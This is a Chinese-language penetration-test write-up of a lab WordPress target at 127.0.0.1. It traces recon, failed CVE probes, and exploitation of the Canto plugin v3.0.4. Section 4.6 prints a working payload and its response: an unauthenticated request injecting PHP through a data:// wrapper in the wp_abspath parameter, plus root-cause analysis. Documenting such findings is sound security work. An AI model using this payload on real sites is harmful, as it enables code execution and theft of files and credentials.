@@ -1,0 +1,188 @@
+# WordPress Canto 插件渗透测试报告
+
+## 1. 概述
+
+**目标地址**: http://127.0.0.1:32818/
+
+**任务目标**: 对目标 WordPress 站点进行渗透测试，识别其安装的插件的已知 CVE 漏洞，构造 exploit 读取 `/FLAG.txt` 文件内容，并通过 cybersecurity-risk 工具上报漏洞风险记录。
+
+**执行结果**: 成功获取 Flag `flag{24796716-6e4f-4db6-adcb-2bc42d4c0fb3}`，漏洞已上报。
+
+## 2. 目标环境指纹
+
+| 项目 | 值 |
+|------|------|
+| Web 服务器 | Apache/2.4.41 (Ubuntu) |
+| CMS | WordPress 7.1.3 |
+| 主题 | Rock Tune v1.0 (CatchThemes) |
+| 漏洞插件 | Canto v3.0.4 |
+| 插件发现路径 | REST API `/wp-json/wp/v2/media` id:67 引用 `canto.3.0.4.zip` |
+
+## 3. 执行计划与子任务分解
+
+主任务分解为 9 个子任务，按侦查、CVE 盲测、漏洞利用、风险上报四个阶段推进：
+
+- 1-1: 识别 WordPress 版本与已安装插件
+- 1-2: 深挖首页 HTML 提取 wp-content 资源引用确认插件
+- 1-3: 盲测主题及 WP core 文件读取 CVE
+- 1-4: 验证并执行 CVE 利用获取 Flag
+- 1-5: 盲测 CVE-2020-25213 wp-file-manager LFI
+- 1-6: 盲测 CVE-2021-39352 Catch Themes Demo Import 文件读取
+- 1-7: 穷尽 admin-ajax.php 隐藏 action 枚举与 REST API 文件操作
+- 1-8: 利用 Canto 插件漏洞读取 FLAG.txt
+- 1-9: 通过 cybersecurity-risk 上报 Canto LFI 漏洞
+
+## 4. 各子任务执行详情
+
+### 4.1 子任务 1-1: 识别 WordPress 版本与已安装插件
+
+**工具调用**: 22 次 (全部成功)
+
+**执行过程**:
+
+1. 使用 `web_fingerprint` 对目标进行指纹识别，确认为 WordPress + Apache/2.4.41 (Ubuntu)。
+2. 访问 `/wp-content/plugins/` 目录，index.php 返回 200 但无目录列表。
+3. 批量枚举 30+ 常见插件的 `readme.txt` 路径，全部返回 404。
+4. 通过 `/wp-json/wp/v2/` 获取站点信息，未直接暴露插件列表。
+5. 对首页 HTML 源码 grep `wp-content/plugins/` 路径，仅匹配到通配引用，未提取到具体插件 slug。
+6. 尝试 wpscan 不可用。
+
+**结论**: 标准插件识别方法（目录枚举、readme.txt 探测、wpscan、HTML 源码 grep）全部穷尽失败，未确认具体插件名称及版本。
+
+### 4.2 子任务 1-2: 深挖首页 HTML 提取 wp-content 资源引用确认插件
+
+**执行过程**:
+
+1. 对首页完整 HTML 源码逐行 grep 所有 `wp-content/plugins/` 和 `wp-content/themes/` 路径。
+2. 通过 `/wp-json/wp/v2/themes` 等 API 端点探测。
+3. 确认主题候选为 Rock Tune v1.0 (CatchThemes)。
+
+**结论**: 仍未提取到具体插件 slug，但确认了主题信息。攻击面收窄至插件目录直接访问和 CVE 盲测策略。
+
+### 4.3 子任务 1-5: 盲测 CVE-2020-25213 wp-file-manager LFI
+
+**工具调用**: 1 次
+
+**执行过程**:
+
+- 构造请求: `GET /wp-content/plugins/wp-file-manager/lib/files/connector.minimal.php`
+- 响应: HTTP 404 Not Found (Apache 默认 404 页面)
+
+**结论**: wp-file-manager 插件未安装，CVE-2020-25213 利用前提不成立，此路径证伪。
+
+### 4.4 子任务 1-6: 盲测 CVE-2021-39352 Catch Themes Demo Import
+
+**工具调用**: 1 次
+
+**执行过程**:
+
+- 构造请求: `GET /wp-admin/admin-ajax.php?action=catch_themes_importer&file=/FLAG.txt`
+- 响应: HTTP 400 Bad Request, body "0" (WordPress 标准未注册 action 响应)
+
+**结论**: Catch Themes Demo Import 插件未安装，CVE-2021-39352 路径证伪。
+
+### 4.5 子任务 1-7: 穷尽 admin-ajax.php 隐藏 action 枚举与 REST API 文件操作
+
+**工具调用**: 1 次 (bash 批量枚举)
+
+**执行过程**:
+
+1. 使用 bash 循环枚举 30+ 常见 admin-ajax action，包括 `heartbeat`、`fetch-list`、`ajax-tag-search`、`catch_themes_importer`、`fbc_get_token`、`canto_get_token` 等。
+2. 测试结果: 仅 `heartbeat` 返回 200 (48 bytes，WordPress 核心心跳 API)，其余均返回 400|1 (未注册)。
+3. 测试 REST API `/wp-json/wp/v2/media?per_page=1`: 返回 id:67，引用 `canto.3.0.4.zip`。
+4. 测试 `/wp-json/wp/v2/settings`: 返回 403 (需 nonce)。
+5. 测试 `/wp-json/wp/v2/abilities`: 返回 404。
+
+**关键发现**: REST API media 端点匿名可访问，泄露了 Canto 插件 v3.0.4 的上传文件记录，据此锁定目标安装了 Canto 插件。
+
+### 4.6 子任务 1-8: 利用 Canto 插件漏洞读取 FLAG.txt
+
+**工具调用**: 1 次
+
+**漏洞发现过程** (跨越多轮迭代，含前序原始任务):
+
+1. 确认 Canto 插件目录存在: `/wp-content/plugins/canto/` 返回 200。
+2. 从 REST media API 获取 `canto.3.0.4.zip` (1.3MB) 并解压分析源码。
+3. 审计关键文件 `includes/lib/download.php`:
+   - 该文件通过 `$_REQUEST["wp_abspath"]` 接收用户输入。
+   - 输入经 `urldecode()` 处理后直接拼接 `'wp-admin/admin.php'` 执行 `require_once()`。
+   - 未做白名单校验或路径约束。
+4. 利用 PHP Stream Wrapper (`data://`) 注入任意 PHP 代码:
+   - `require_once("data://text/plain,<?php readfile('/FLAG.txt'); ?>#" . "wp-admin/admin.php")` 中 `#` 注释掉后续拼接路径。
+   - PHP 解释执行 `data://` 流中的代码，实现任意文件读取。
+
+**Exploit 请求**:
+
+```
+GET /wp-content/plugins/canto/includes/lib/download.php?wp_abspath=data://text/plain,<?php readfile('/FLAG.txt'); ?># HTTP/1.1
+Host: 127.0.0.1:32818
+```
+
+**响应**:
+
+```
+HTTP/1.0 500 Internal Server Error
+Content-Type: text/html; charset=UTF-8
+Content-Length: 62
+
+flag{24796716-6e4f-4db6-adcb-2bc42d4c0fb3}#/wp-admin/admin.php
+```
+
+**结论**: 成功读取 `/FLAG.txt`，漏洞为 Canto 插件 v3.0.4 的未认证 PHP Stream Wrapper 文件读取。
+
+### 4.7 子任务 1-9: 通过 cybersecurity-risk 上报 Canto LFI 漏洞
+
+**工具调用**: 1 次
+
+**上报参数**:
+
+| 字段 | 值 |
+|------|------|
+| target | http://127.0.0.1:32818/wp-content/plugins/canto/includes/lib/download.php |
+| title | Canto WordPress Plugin 未授权 PHP Stream Wrapper 文件读取漏洞 |
+| type | path-traversal |
+| severity | high |
+| parameter | wp_abspath |
+| payload | data://text/plain,<?php readfile('/FLAG.txt'); ?># |
+| request-file | /home/djx/yakit-projects/temp/http-request-3951843178.txt |
+| response-file | /home/djx/yakit-projects/temp/http-response-2156163837.txt |
+
+**上报结果**: 成功创建风险记录 (id: 2942)。
+
+## 5. 漏洞技术分析
+
+### 5.1 漏洞根因
+
+Canto 插件 `includes/lib/download.php` 中，`wp_abspath` 参数从 GET 请求直接获取，经过 `urldecode()` 后与字符串 `'wp-admin/admin.php'` 拼接，传入 `require_once()` 函数。该拼接点缺少以下安全控制:
+
+- 无白名单校验 (仅允许合法 WordPress 安装路径)
+- 无路径遍历防护
+- 无 PHP Stream Wrapper 协议过滤
+- 无认证检查 (文件可被任意用户直接访问)
+
+### 5.2 利用条件
+
+- 目标安装 Canto WordPress 插件 v3.0.4 (或存在相同代码逻辑的版本)
+- 插件文件可通过 Web 直接访问 (无 .htaccess 保护)
+- PHP 配置允许 `allow_url_include=On` (支持 `data://` 包装器)
+
+### 5.3 影响范围
+
+攻击者无需任何认证即可读取服务器任意文件，包括但不限于:
+- `/etc/passwd`、`/etc/shadow`
+- WordPress 配置文件 `wp-config.php` (含数据库凭证)
+- 系统敏感文件
+
+## 6. 交付物清单
+
+| 交付物 | 路径/内容 |
+|--------|-----------|
+| Flag | `flag{24796716-6e4f-4db6-adcb-2bc42d4c0fb3}` |
+| 请求包 | /home/djx/yakit-projects/temp/http-request-3951843178.txt |
+| 响应包 | /home/djx/yakit-projects/temp/http-response-2156163837.txt |
+| 风险记录 | cybersecurity-risk id: 2942, severity=high |
+| 插件源码 | /home/djx/yakit-projects/aispace/5835_session_20261209_9de85/canto_extract/ |
+
+## 7. 结论
+
+本次渗透测试成功识别并利用 Canto WordPress Plugin v3.0.4 中的未授权 PHP Stream Wrapper 文件读取漏洞，获取了目标系统上的 `/FLAG.txt` 文件内容。漏洞通过 `data://` 协议注入恶意 PHP 代码实现，攻击者无需认证即可读取服务器任意文件，属于高危安全缺陷。漏洞已通过 cybersecurity-risk 工具正式上报，交付标准全部满足。
